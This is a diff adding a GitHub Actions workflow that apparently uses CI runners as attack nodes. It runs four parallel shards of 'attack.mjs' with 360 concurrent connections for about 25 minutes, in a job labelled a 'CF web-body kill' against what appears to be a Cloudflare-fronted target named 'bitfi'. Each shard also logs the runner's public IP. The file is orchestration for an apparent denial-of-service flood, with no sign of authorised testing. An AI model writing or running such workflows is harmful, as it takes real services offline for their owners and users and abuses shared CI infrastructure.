@@ -1,0 +1,33 @@
+name: bitfi-cf-kill-auth2
+
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  cf:
+    name: cf-auth2-shard-${{ matrix.shard }}
+    runs-on: ubuntu-latest
+    timeout-minutes: 35
+    strategy:
+      fail-fast: false
+      max-parallel: 4
+      matrix:
+        shard: [0, 1, 2, 3]
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with:
+          node-version: 20
+      - name: Runner info
+        run: echo "shard=${{ matrix.shard }} host=$(hostname) ip=$(curl -sS -m 10 https://api.ipify.org || true) date=$(date -u +%FT%TZ)"
+      - name: Run CF web-body kill shard ${{ matrix.shard }}
+        env:
+          DURATION_MS: "1500000"
+          CONCURRENCY: "360"
+          TIMEOUT_MS: "15000"
+        run: node attack.mjs --shard ${{ matrix.shard }}
